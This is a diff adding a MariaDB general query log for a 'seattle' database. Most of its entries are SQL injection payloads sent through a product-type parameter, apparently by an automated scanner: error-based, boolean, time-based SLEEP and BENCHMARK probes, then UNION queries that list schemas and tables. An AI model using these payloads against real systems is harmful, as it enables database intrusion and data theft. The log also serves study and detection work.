@@ -1,0 +1,250 @@
+/usr/libexec/mysqld, Version: 10.0.23-MariaDB-log (MariaDB Server). started with:
+Tcp port: 0  Unix socket: /var/lib/mysql/mysql.sock
+Time                 Id Command    Argument
+250127 23:34:52	    2 Connect	UNKNOWN_MYSQL_USER@localhost as anonymous on 
+		    2 Connect	Access denied for user 'UNKNOWN_MYSQL_USER'@'localhost' (using password: NO)
+250127 23:38:25	    3 Connect	root@localhost as anonymous on 
+		    3 Init DB	seattle
+		    3 Query	SELECT * FROM tblProducts WHERE type =2
+		    3 Quit	
+250127 23:38:26	    4 Connect	root@localhost as anonymous on 
+		    4 Init DB	seattle
+		    4 Query	SELECT * FROM tblProducts WHERE type =2
+		    4 Quit	
+		    5 Connect	root@localhost as anonymous on 
+		    5 Init DB	seattle
+		    5 Query	SELECT * FROM tblProducts WHERE type =2
+		    5 Quit	
+		    6 Connect	root@localhost as anonymous on 
+		    6 Init DB	seattle
+		    6 Query	SELECT * FROM tblProducts WHERE type =1688
+		    6 Quit	
+		    7 Connect	root@localhost as anonymous on 
+		    7 Init DB	seattle
+		    7 Query	SELECT * FROM tblProducts WHERE type =2),()"'((.,
+		    7 Quit	
+250127 23:38:27	    8 Connect	root@localhost as anonymous on 
+		    8 Init DB	seattle
+		    8 Query	SELECT * FROM tblProducts WHERE type =2'gRZWtW<'">kHXTcs
+		    8 Quit	
+250127 23:38:33	    9 Connect	root@localhost as anonymous on 
+		    9 Init DB	seattle
+		    9 Query	SELECT * FROM tblProducts WHERE type =2) AND 4212=3706 AND (5879=5879
+		    9 Quit	
+		   10 Connect	root@localhost as anonymous on 
+		   10 Init DB	seattle
+		   10 Query	SELECT * FROM tblProducts WHERE type =2) AND 4756=4756 AND (2431=2431
+		   10 Quit	
+		   11 Connect	root@localhost as anonymous on 
+		   11 Init DB	seattle
+		   11 Query	SELECT * FROM tblProducts WHERE type =2 AND 6144=2026
+		   11 Quit	
+		   12 Connect	root@localhost as anonymous on 
+		   12 Init DB	seattle
+		   12 Query	SELECT * FROM tblProducts WHERE type =2 AND 4756=4756
+		   12 Quit	
+		   13 Connect	root@localhost as anonymous on 
+		   13 Init DB	seattle
+		   13 Query	SELECT * FROM tblProducts WHERE type =2 AND 2226=8143
+		   13 Quit	
+		   14 Connect	root@localhost as anonymous on 
+		   14 Init DB	seattle
+		   14 Query	SELECT * FROM tblProducts WHERE type =(SELECT CONCAT(CONCAT(0x717a7a6271,(CASE WHEN (9628=9628) THEN 0x31 ELSE 0x30 END)),0x7170786a71))
+		   14 Quit	
+		   15 Connect	root@localhost as anonymous on 
+		   15 Init DB	seattle
+		   15 Query	SELECT * FROM tblProducts WHERE type =2 AND (SELECT 2*(IF((SELECT * FROM (SELECT CONCAT(0x717a7a6271,(SELECT (ELT(2042=2042,1))),0x7170786a71,0x78))s), 8446744073709551610, 8446744073709551610)))
+		   15 Quit	
+		   16 Connect	root@localhost as anonymous on 
+		   16 Init DB	seattle
+		   16 Query	SELECT * FROM tblProducts WHERE type =2 OR (SELECT 2*(IF((SELECT * FROM (SELECT CONCAT(0x717a7a6271,(SELECT (ELT(9920=9920,1))),0x7170786a71,0x78))s), 8446744073709551610, 8446744073709551610)))
+		   16 Quit	
+		   17 Connect	root@localhost as anonymous on 
+		   17 Init DB	seattle
+		   17 Query	SELECT * FROM tblProducts WHERE type =2 AND EXP(~(SELECT * FROM (SELECT CONCAT(0x717a7a6271,(SELECT (ELT(9916=9916,1))),0x7170786a71,0x78))x))
+		   17 Quit	
+		   18 Connect	root@localhost as anonymous on 
+		   18 Init DB	seattle
+		   18 Query	SELECT * FROM tblProducts WHERE type =2 OR EXP(~(SELECT * FROM (SELECT CONCAT(0x717a7a6271,(SELECT (ELT(7524=7524,1))),0x7170786a71,0x78))x))
+		   18 Quit	
+		   19 Connect	root@localhost as anonymous on 
+		   19 Init DB	seattle
+		   19 Query	SELECT * FROM tblProducts WHERE type =2 AND GTID_SUBSET(CONCAT(0x717a7a6271,(SELECT (ELT(7398=7398,1))),0x7170786a71),7398)
+		   19 Quit	
+		   20 Connect	root@localhost as anonymous on 
+		   20 Init DB	seattle
+		   20 Query	SELECT * FROM tblProducts WHERE type =2 OR GTID_SUBSET(CONCAT(0x717a7a6271,(SELECT (ELT(1667=1667,1))),0x7170786a71),1667)
+		   20 Quit	
+		   21 Connect	root@localhost as anonymous on 
+		   21 Init DB	seattle
+		   21 Query	SELECT * FROM tblProducts WHERE type =2 AND JSON_KEYS((SELECT CONVERT((SELECT CONCAT(0x717a7a6271,(SELECT (ELT(7882=7882,1))),0x7170786a71)) USING utf8)))
+		   21 Quit	
+		   22 Connect	root@localhost as anonymous on 
+		   22 Init DB	seattle
+		   22 Query	SELECT * FROM tblProducts WHERE type =2 OR JSON_KEYS((SELECT CONVERT((SELECT CONCAT(0x717a7a6271,(SELECT (ELT(3402=3402,1))),0x7170786a71)) USING utf8)))
+		   22 Quit	
+		   23 Connect	root@localhost as anonymous on 
+		   23 Init DB	seattle
+		   23 Query	SELECT * FROM tblProducts WHERE type =2 AND (SELECT 4486 FROM(SELECT COUNT(*),CONCAT(0x717a7a6271,(SELECT (ELT(4486=4486,1))),0x7170786a71,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)
+		   23 Quit	
+		   24 Connect	root@localhost as anonymous on 
+		   24 Init DB	seattle
+		   24 Query	SELECT * FROM tblProducts WHERE type =(SELECT CONCAT(0x717a7a6271,(ELT(4652=4652,1)),0x7170786a71))
+		   24 Quit	
+250127 23:38:34	   25 Connect	root@localhost as anonymous on 
+		   25 Init DB	seattle
+		   25 Query	SELECT * FROM tblProducts WHERE type =2
+		   25 Quit	
+		   26 Connect	root@localhost as anonymous on 
+		   26 Init DB	seattle
+		   26 Query	SELECT * FROM tblProducts WHERE type =2
+		   26 Quit	
+		   27 Connect	root@localhost as anonymous on 
+		   27 Init DB	seattle
+		   27 Query	SELECT * FROM tblProducts WHERE type =2
+		   27 Quit	
+		   28 Connect	root@localhost as anonymous on 
+		   28 Init DB	seattle
+		   28 Query	SELECT * FROM tblProducts WHERE type =2
+		   28 Quit	
+		   29 Connect	root@localhost as anonymous on 
+		   29 Init DB	seattle
+		   29 Query	SELECT * FROM tblProducts WHERE type =2
+		   29 Quit	
+		   30 Connect	root@localhost as anonymous on 
+		   30 Init DB	seattle
+		   30 Query	SELECT * FROM tblProducts WHERE type =2
+		   30 Quit	
+		   31 Connect	root@localhost as anonymous on 
+		   31 Init DB	seattle
+		   31 Query	SELECT * FROM tblProducts WHERE type =2
+		   31 Quit	
+		   32 Connect	root@localhost as anonymous on 
+		   32 Init DB	seattle
+		   32 Query	SELECT * FROM tblProducts WHERE type =2
+		   32 Quit	
+		   33 Connect	root@localhost as anonymous on 
+		   33 Init DB	seattle
+		   33 Query	SELECT * FROM tblProducts WHERE type =2
+		   33 Quit	
+		   34 Connect	root@localhost as anonymous on 
+		   34 Init DB	seattle
+		   34 Query	SELECT * FROM tblProducts WHERE type =2
+		   34 Quit	
+		   35 Connect	root@localhost as anonymous on 
+		   35 Init DB	seattle
+		   35 Query	SELECT * FROM tblProducts WHERE type =2
+		   35 Quit	
+		   36 Connect	root@localhost as anonymous on 
+		   36 Init DB	seattle
+		   36 Query	SELECT * FROM tblProducts WHERE type =2;SELECT SLEEP(5)#
+		   36 Quit	
+		   37 Connect	root@localhost as anonymous on 
+		   37 Init DB	seattle
+		   37 Query	SELECT * FROM tblProducts WHERE type =2;SELECT SLEEP(5)
+		   37 Quit	
+		   38 Connect	root@localhost as anonymous on 
+		   38 Init DB	seattle
+		   38 Query	SELECT * FROM tblProducts WHERE type =2;(SELECT * FROM (SELECT(SLEEP(5)))dCOB)#
+		   38 Quit	
+		   39 Connect	root@localhost as anonymous on 
+		   39 Init DB	seattle
+		   39 Query	SELECT * FROM tblProducts WHERE type =2;(SELECT * FROM (SELECT(SLEEP(5)))QZMC)
+		   39 Quit	
+		   40 Connect	root@localhost as anonymous on 
+		   40 Init DB	seattle
+		   40 Query	SELECT * FROM tblProducts WHERE type =2;SELECT BENCHMARK(5000000,MD5(0x644c504e))#
+		   40 Quit	
+		   41 Connect	root@localhost as anonymous on 
+		   41 Init DB	seattle
+		   41 Query	SELECT * FROM tblProducts WHERE type =2;SELECT BENCHMARK(5000000,MD5(0x764b775a))
+		   41 Quit	
+		   42 Connect	root@localhost as anonymous on 
+		   42 Init DB	seattle
+		   42 Query	SELECT * FROM tblProducts WHERE type =2 AND (SELECT 3075 FROM (SELECT(SLEEP(5)))KtfF)
+250127 23:38:39	   42 Quit	
+		   43 Connect	root@localhost as anonymous on 
+		   43 Init DB	seattle
+		   43 Query	SELECT * FROM tblProducts WHERE type =2 AND (SELECT 3075 FROM (SELECT(SLEEP(0)))KtfF)
+		   43 Quit	
+		   44 Connect	root@localhost as anonymous on 
+		   44 Init DB	seattle
+		   44 Query	SELECT * FROM tblProducts WHERE type =2 AND (SELECT 3075 FROM (SELECT(SLEEP(5)))KtfF)
+250127 23:38:44	   44 Quit	
+		   45 Connect	root@localhost as anonymous on 
+		   45 Init DB	seattle
+		   45 Query	SELECT * FROM tblProducts WHERE type =2 ORDER BY 1-- -
+		   45 Quit	
+		   46 Connect	root@localhost as anonymous on 
+		   46 Init DB	seattle
+		   46 Query	SELECT * FROM tblProducts WHERE type =2 ORDER BY 6650-- -
+		   46 Quit	
+		   47 Connect	root@localhost as anonymous on 
+		   47 Init DB	seattle
+		   47 Query	SELECT * FROM tblProducts WHERE type =2 ORDER BY 10-- -
+		   47 Quit	
+		   48 Connect	root@localhost as anonymous on 
+		   48 Init DB	seattle
+		   48 Query	SELECT * FROM tblProducts WHERE type =2 ORDER BY 6-- -
+		   48 Quit	
+		   49 Connect	root@localhost as anonymous on 
+		   49 Init DB	seattle
+		   49 Query	SELECT * FROM tblProducts WHERE type =2 ORDER BY 4-- -
+		   49 Quit	
+		   50 Connect	root@localhost as anonymous on 
+		   50 Init DB	seattle
+		   50 Query	SELECT * FROM tblProducts WHERE type =2 ORDER BY 5-- -
+		   50 Quit	
+		   51 Connect	root@localhost as anonymous on 
+		   51 Init DB	seattle
+		   51 Query	SELECT * FROM tblProducts WHERE type =2 UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,0x45717a45657a424274456a66674473496a6c4e6e4564596b594347556b6f4b527a77646447424252,0x7170786a71),NULL,NULL-- -
+		   51 Quit	
+		   52 Connect	root@localhost as anonymous on 
+		   52 Init DB	seattle
+		   52 Query	SELECT * FROM tblProducts WHERE type =2 UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,0x45717a45657a424274456a66674473496a6c4e6e4564596b594347556b6f4b527a77646447424252,0x7170786a71),NULL,NULL UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,0x6c44515375554a4158724b71636a49586653635067656d72586b63726e664e4f7579644d4b584f54,0x7170786a71),NULL,NULL-- -
+		   52 Quit	
+		   53 Connect	root@localhost as anonymous on 
+		   53 Init DB	seattle
+		   53 Query	SELECT * FROM tblProducts WHERE type =2 UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,0x45717a45657a424274456a66674473496a6c4e6e4564596b594347556b6f4b527a77646447424252,0x7170786a71),NULL,NULL FROM (SELECT 0 AS eISq UNION SELECT 1 UNION SELECT 2 UNION SELECT 3 UNION SELECT 4 UNION SELECT 5 UNION SELECT 6 UNION SELECT 7 UNION SELECT 8 UNION SELECT 9 UNION SELECT 10 UNION SELECT 11 UNION SELECT 12 UNION SELECT 13 UNION SELECT 14) AS MNyh-- -
+		   53 Quit	
+		   54 Connect	root@localhost as anonymous on 
+		   54 Init DB	seattle
+		   54 Query	SELECT * FROM tblProducts WHERE type =2 UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,(CASE WHEN (3301=                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                3301) THEN 1 ELSE 0 END),0x7170786a71),NULL,NULL-- -
+		   54 Quit	
+250127 23:38:50	   55 Connect	root@localhost as anonymous on 
+		   55 Init DB	seattle
+		   55 Query	SELECT * FROM tblProducts WHERE type =2 UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,(CASE WHEN (VERSION() LIKE 0x254d61726961444225) THEN 1 ELSE 0 END),0x7170786a71),NULL,NULL-- -
+		   55 Quit	
+		   56 Connect	root@localhost as anonymous on 
+		   56 Init DB	seattle
+		   56 Query	SELECT * FROM tblProducts WHERE type =2 UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,JSON_ARRAYAGG(CONCAT_WS(0x616367776263,IFNULL(CAST(schema_name AS NCHAR),0x20))),0x7170786a71),NULL,NULL FROM INFORMATION_SCHEMA.SCHEMATA-- -
+		   56 Quit	
+		   57 Connect	root@localhost as anonymous on 
+		   57 Init DB	seattle
+		   57 Query	SELECT * FROM tblProducts WHERE type =2 UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,IFNULL(CAST(schema_name AS NCHAR),0x20),0x7170786a71),NULL,NULL FROM INFORMATION_SCHEMA.SCHEMATA-- -
+		   57 Quit	
+250127 23:39:19	   58 Connect	root@localhost as anonymous on 
+		   58 Init DB	seattle
+		   58 Query	SELECT * FROM tblProducts WHERE type =2
+		   58 Quit	
+		   59 Connect	root@localhost as anonymous on 
+		   59 Init DB	seattle
+		   59 Query	SELECT * FROM tblProducts WHERE type =2 UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,JSON_ARRAYAGG(CONCAT_WS(0x616367776263,IFNULL(CAST(table_name AS NCHAR),0x20))),0x7170786a71),NULL,NULL FROM INFORMATION_SCHEMA.TABLES WHERE table_schema IN (0x73656174746c65)-- -
+		   59 Quit	
+250127 23:39:20	   60 Connect	root@localhost as anonymous on 
+		   60 Init DB	seattle
+		   60 Query	SELECT * FROM tblProducts WHERE type =2 UNION ALL SELECT NULL,NULL,CONCAT(0x717a7a6271,IFNULL(CAST(table_name AS NCHAR),0x20),0x7170786a71),NULL,NULL FROM INFORMATION_SCHEMA.TABLES WHERE table_schema IN (0x73656174746c65)-- -
+		   60 Quit	
+250128  0:11:36	   61 Connect	root@localhost as anonymous on 
+		   61 Init DB	seattle
+		   61 Query	SELECT * FROM tblProducts WHERE type =2
+		   61 Quit	
+/usr/libexec/mysqld, Version: 10.0.23-MariaDB-log (MariaDB Server). started with:
+Tcp port: 0  Unix socket: /var/lib/mysql/mysql.sock
+Time                 Id Command    Argument
+250128  0:30:34	    2 Connect	UNKNOWN_MYSQL_USER@localhost as anonymous on 
+		    2 Connect	Access denied for user 'UNKNOWN_MYSQL_USER'@'localhost' (using password: NO)
+250128  0:36:47	    3 Connect	root@localhost as anonymous on 
+250128  0:36:48	    3 Init DB	seattle
+		    3 Query	SELECT * FROM tblProducts WHERE type =2
+		    3 Quit	
